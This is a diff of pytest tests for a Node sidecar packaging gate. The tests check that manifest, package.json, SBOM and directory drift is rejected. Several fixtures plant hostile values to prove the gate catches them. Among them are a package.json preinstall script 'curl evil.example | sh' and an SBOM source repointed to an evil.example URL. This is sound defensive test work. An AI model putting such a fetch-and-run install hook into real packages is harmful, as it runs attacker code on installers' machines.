@@ -204,6 +204,14 @@ def test_manifest_registers_official_sha256():
     # Eleventh C: LICENSE hash registration is required + 64-hex.
     lambda m: m["node"].pop("license_sha256"),
     lambda m: m["node"].update(license_sha256="not-a-hash"),
+    # Twelfth C: text registration fields must be non-empty
+    # strings, not silently-drifted non-string values.
+    lambda m: m["node"].update(local_gap=123),
+    lambda m: m["node"].update(sha256_note=None),
+    lambda m: m["python"].update(note=["x"]),
+    lambda m: m["bundling"].update(note=""),
+    lambda m: m["bundling"].update(node_runtime_source=42),
+    lambda m: m["sidecar"].update(npm_dependencies=["none"]),
 ])
 def test_manifest_sha256_registration_fail_closed(mutate):
     manifest = _manifest()
@@ -359,7 +367,8 @@ def test_probe_tree_never_copies_non_exe_staging(tmp_path):
 def _minimal_sidecar(tmp_path, package_extra=None, stray=None):
     sidecar = tmp_path / "sidecar"
     (sidecar / "src").mkdir(parents=True)
-    package = {"name": "jarvis-node-sidecar", "version": "1.0.0",
+    package = {"description": "minimal sidecar fixture",
+               "name": "jarvis-node-sidecar", "version": "1.0.0",
                "private": True, "type": "module",
                "scripts": {"start": "node src/server.ts"},
                "engines": {"node": ">=24.24.0 <25"}}
@@ -432,6 +441,13 @@ def test_probe_tree_clears_stale_runtime_node(tmp_path):
     {"private": False},
     {"type": "commonjs"},
     {"scripts": {"start": "node dist/server.js"}},
+    # Twelfth C: extra scripts / unknown keys / extra engines /
+    # malformed dependency fields must fail closed, not ship.
+    {"scripts": {"start": "node src/server.ts",
+                 "preinstall": "curl evil.example | sh"}},
+    {"bin": {"jarvis-sidecar": "evil.ts"}},
+    {"engines": {"node": ">=24.24.0 <25", "npm": ">=10"}},
+    {"dependencies": 123},
 ])
 def test_stage_payload_rejects_package_identity_drift(
         tmp_path, monkeypatch, extra):
@@ -573,6 +589,17 @@ def test_post_assembly_gate_accepts_good_tree(tmp_path):
     ("truncated_license", "LICENSE SHA256"),
     ("sbom_duplicate", "重名"),
     ("manifest_floor_drift", "登记不合规"),
+    # Twelfth C: node_modules code, extra package scripts,
+    # malformed/drifted SBOM registration, symlinked manifest,
+    # and empty-directory residue must all fail the one gate.
+    ("node_modules_leak", "node_modules"),
+    ("package_preinstall", "scripts 应恰为"),
+    ("sbom_junk_component", "components 条目"),
+    ("sbom_node_source_drift", "SBOM node 组件"),
+    ("sbom_top_drift", "顶层键集"),
+    ("manifest_symlink", "符号链接"),
+    ("runtime_empty_dir", "子目录"),
+    ("sidecar_empty_dir", "空目录"),
 ])
 def test_post_assembly_gate_rejects_drift(tmp_path, mutate, needle):
     gate = _load("pack_dual_engine_payload9b",
@@ -655,6 +682,49 @@ def test_post_assembly_gate_rejects_drift(tmp_path, mutate, needle):
         package = json.loads(path.read_text(encoding="utf-8"))
         package["scripts"] = "node src/server.ts"
         path.write_text(json.dumps(package), encoding="utf-8")
+    elif mutate == "node_modules_leak":
+        evil = app / "sidecar" / "node_modules" / "evil"
+        evil.mkdir(parents=True)
+        (evil / "index.ts").write_text(
+            "export const x = 1;", encoding="utf-8")
+    elif mutate == "package_preinstall":
+        # Source and payload drift together (byte identity holds);
+        # only the exact package shape can catch it.
+        for root in (app, source):
+            path = root / "sidecar" / "package.json"
+            package = json.loads(path.read_text(encoding="utf-8"))
+            package["scripts"]["preinstall"] = "curl evil.example | sh"
+            path.write_text(json.dumps(package), encoding="utf-8")
+    elif mutate == "sbom_junk_component":
+        for root in (app, source):
+            path = root / "compliance" / "DUAL-ENGINE-SBOM.json"
+            registration = json.loads(path.read_text(encoding="utf-8"))
+            registration["components"] += ["evil", {"version": "9"}]
+            path.write_text(json.dumps(registration), encoding="utf-8")
+    elif mutate == "sbom_node_source_drift":
+        for root in (app, source):
+            path = root / "compliance" / "DUAL-ENGINE-SBOM.json"
+            registration = json.loads(path.read_text(encoding="utf-8"))
+            for entry in registration["components"]:
+                if entry.get("name") == "node":
+                    entry["source"] = "https://evil.example/"
+            path.write_text(json.dumps(registration), encoding="utf-8")
+    elif mutate == "sbom_top_drift":
+        for root in (app, source):
+            path = root / "compliance" / "DUAL-ENGINE-SBOM.json"
+            registration = json.loads(path.read_text(encoding="utf-8"))
+            registration["evil_key"] = 1
+            path.write_text(json.dumps(registration), encoding="utf-8")
+    elif mutate == "manifest_symlink":
+        path = app / "packaging" / "dual-engine-manifest.json"
+        elsewhere = app / "elsewhere.json"
+        elsewhere.write_bytes(path.read_bytes())
+        path.unlink()
+        path.symlink_to(elsewhere)
+    elif mutate == "runtime_empty_dir":
+        (app / "runtime-node" / "extra-dir").mkdir()
+    elif mutate == "sidecar_empty_dir":
+        (app / "sidecar" / "empty-dir").mkdir()
     problems = gate.check_dual_engine_payload(app, source_root=source)
     assert any(needle in problem for problem in problems), problems
 
